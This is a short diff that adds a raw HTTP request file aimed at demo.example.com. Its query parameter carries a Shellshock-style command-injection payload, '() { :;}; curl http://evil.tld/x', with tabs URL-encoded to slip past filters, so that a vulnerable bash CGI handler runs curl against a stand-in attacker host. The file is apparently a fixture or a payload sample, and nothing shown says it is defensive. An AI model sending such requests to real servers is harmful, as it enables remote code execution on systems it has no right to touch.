@@ -1,0 +1,4 @@
+GET /a?url=()%09{%09:;};%09curl%09http://evil.tld/x HTTP/1.1
+Host: demo.example.com
+Connection: close
+
